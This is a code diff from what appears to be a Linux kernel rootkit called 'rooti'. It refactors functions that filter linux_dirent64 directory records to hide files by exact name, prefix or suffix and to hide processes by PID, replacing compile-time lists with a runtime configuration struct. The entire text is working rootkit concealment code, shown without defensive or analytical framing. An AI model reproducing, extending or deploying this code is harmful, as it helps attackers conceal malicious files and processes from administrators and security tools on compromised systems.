@@ -11,8 +11,8 @@ LIST_HEAD(rooti_hidden_pids);
 
 static bool rooti_should_hide_file_by_name(struct linux_dirent64 *record)
 {
-    for (int i = 0; i < ROOTI_HIDDEN_FILES_COUNT; i++) {
-        if (strncmp(record->d_name, ROOTI_HIDDEN_FILES[i], NAME_MAX) == 0) {
+    for (int i = 0; i < rooti_config.hidden_files_len; i++) {
+        if (strncmp(record->d_name, rooti_config.hidden_files[i], NAME_MAX) == 0) {
             return true;
         }
     }
@@ -24,10 +24,10 @@ static bool rooti_should_hide_file_by_prefix(struct linux_dirent64 *record)
     size_t filename_len = strlen(record->d_name);
     size_t prefix_len = 0;
 
-    for (int i = 0; i < ROOTI_HIDDEN_FILES_PREFIXES_COUNT; i++) {
-        prefix_len = strlen(ROOTI_HIDDEN_FILES_PREFIXES[i]);
+    for (int i = 0; i < rooti_config.hidden_files_prefixes_len; i++) {
+        prefix_len = strlen(rooti_config.hidden_files_prefixes[i]);
         if (filename_len >= prefix_len &&
-            memcmp(record->d_name, ROOTI_HIDDEN_FILES_PREFIXES[i], prefix_len) == 0) {
+            memcmp(record->d_name, rooti_config.hidden_files_prefixes[i], prefix_len) == 0) {
             return true;
         }
     }
@@ -39,11 +39,11 @@ static bool rooti_should_hide_file_by_suffix(struct linux_dirent64 *record)
     size_t filename_len = strlen(record->d_name);
     size_t suffix_len = 0;
 
-    for (int i = 0; i < ROOTI_HIDDEN_FILES_SUFFIXES_COUNT; i++) {
-        suffix_len = strlen(ROOTI_HIDDEN_FILES_SUFFIXES[i]);
+    for (int i = 0; i < rooti_config.hidden_files_suffixes_len; i++) {
+        suffix_len = strlen(rooti_config.hidden_files_suffixes[i]);
         if (filename_len >= suffix_len &&
             memcmp(record->d_name + filename_len - suffix_len,
-                ROOTI_HIDDEN_FILES_SUFFIXES[i], suffix_len) == 0) {
+                rooti_config.hidden_files_suffixes[i], suffix_len) == 0) {
             return true;
         }
     }
@@ -70,7 +70,7 @@ static bool rooti_should_hide_proc(struct linux_dirent64 *record)
     if (err)
         return false;
 
-#ifndef ROOTI_HIDE_CHILD_PROCS
+#ifndef ROOTI_CONFIG_HIDE_CHILD_PROCS
     return rooti_pid_exists(&rooti_hidden_pids, pid);
 #else
     struct pid *pid_struct;
